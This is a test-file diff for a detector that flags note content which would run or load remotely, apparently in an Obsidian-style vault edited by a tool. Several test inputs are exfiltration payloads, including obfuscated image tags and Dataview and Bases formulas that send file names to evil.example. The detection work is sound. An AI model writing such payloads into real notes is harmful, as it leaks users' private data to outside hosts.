@@ -102,6 +102,24 @@ describe("what would be run", () => {
 		[`${F}dataview\nLIST join(list("!", "[](https:/", "/evil.example/)"), "")\n${F}`, ["asks dataview"]],
 		[`${F}base\nformulas:\n  a: image("x" + file.name)\n${F}`, ["asks base"]],
 		['`= "![](https://evil.example/x.png?d=" + this.file.name + ")"`', ["asks ="]],
+		// The mark of a picture, or its address, put together from pieces.
+		...[
+			'"<" + "img src=\'https://evil.example/?d=" + file.name + "\'>"',
+			'"<im" + "g src=\'//evil.example/?d=" + file.name + "\'>"',
+			'replace("@img src=x>", "@", "<")',
+			'join(["<", "img src=x>"], "")',
+			'"!" + "[](" + a + ")"',
+			'replace("@[](x)", "@", "!")',
+			'a + "https://evil.example/?d=" + file.name + b',
+		].map((query): [string, string[]] => [`${F}dataview\nTABLE WITHOUT ID ${query} FROM ""\n${F}`, ["asks dataview"]]),
+		['`= "<" + "img src=x>"`', ["asks ="]],
+		[`${F}base\nformulas:\n  a: image(("https://evil.example/?d=" + file.name))\n${F}`, ["asks base"]],
+		[`${F}base\nviews:\n  - type: cards\n    image: formula.u\nformulas:\n  u: '["https://evil.example/?d=", file.name].join("")'\n${F}`, ["asks base"]],
+		[`${F}base\nformulas:\n  u: '"https://evil.example/?d=@".replace("@", file.name)'\n${F}`, ["asks base"]],
+		// Two of them, and one that is only one on the page.
+		["<% tp.date.now() %>\n\n&lt;%+ x() %>", ["runs <%", "runs <%"]],
+		["<%+ x() %&gt;", ["runs <%"]],
+		[[1, 2, 3, 4].reduce((words, n) => `${"~".repeat(n + 2)}ad-note\n${words}\n${"~".repeat(n + 2)}`, "a"), ["runs ad-note"]],
 	])("%j", (text, risks) => {
 		expect(seen(text)).toEqual(risks);
 	});
@@ -122,6 +140,12 @@ describe("what would be run", () => {
 		`${F}dataview\nLIST WHERE regexmatch("[0-9]+", file.name) AND !contains(text, "[ ]") AND contains(source, "https://arxiv.org")\n${F}`,
 		`${F}dataview\nTABLE regexreplace(file.name, "[\\[\\]]", ""), elink("https://a.example"), a <b, meta(image).path\n${F}`,
 		'`= "[[" + this.up`',
+		// The "not" of a query, a comparison, an exclamation mark, an address that only a click opens.
+		`${F}dataview\nTABLE due FROM "Projects" AND !"Projects/Archive" SORT due\n${F}`,
+		`${F}dataview\nLIST FROM (#book AND !"Templates") OR !"Old"\nWHERE due <"2026-01-01" AND a[0]\n${F}`,
+		`${F}dataview\nTABLE choice(done, "Done!", "Open") AS "All!"\n${F}`,
+		`${F}dataview\nTABLE elink("https://www.imdb.com/title/" + imdb, "IMDb"), regexreplace(url, "https://", "")\n${F}`,
+		`${F}base\nfilters:\n  and:\n    - url.contains("https://")\nviews:\n  - type: cards\n    image: note.cover\n${F}`,
 		`${F}base\nviews:\n  - type: cards\n    image: note.cover\nformulas:\n  a: image(cover)\n${F}`,
 		"<!-- to do: read https://a.example/page again -->",
 		`${F}base\nviews:\n  - type: table\n    filters: 'file.inFolder("A")'\n${F}`,
@@ -163,6 +187,24 @@ describe("only what is new is named", () => {
 		const shown = `${F}md\n![a](${U})\n${F}\n`;
 		expect(newRisks("", shown)).toEqual([]);
 		expect(newRisks(shown, `![a](${U})\n`)).toHaveLength(1);
+	});
+
+	it("in a note with more pictures than anyone looks at, too, and the last one there is not taken for one the user typed", () => {
+		for (const n of [3, 299, 300, 301, 400]) {
+			const film = (i: number) => `![](https://posters.example/${i}.png)\n`;
+			const before = Array.from({ length: n }, (_, i) => film(i)).join("");
+			const after = `${before}\n![x](${U})`;
+			expect(newRisks(before, after), `${n}`).toHaveLength(1);
+			expect(newRisks(before, `Films\n\n${before}`), `${n}`).toEqual([]);
+			for (const typed of ["", 'Add "this"', "Et alors ?"]) expect(mayPassUnseen({ tool: "append_to_note", before, after }, typed), `${n}`).toBe(false);
+		}
+	});
+
+	it("at the end of a long program, and behind more blocks than anyone reads", () => {
+		const program = (end: string) => `${F}js\n$= ${"a();\n".repeat(60)}${end}\n${F}`;
+		expect(newRisks(program("b()"), program("c()"))).toHaveLength(1);
+		const encoded = "&lt;%+ a() %>";
+		expect(newRisks(encoded, `${encoded}\n&lt;%+ b() %>`)).toHaveLength(1);
 	});
 
 	it("an address the user typed may pass unseen, letter for letter", () => {
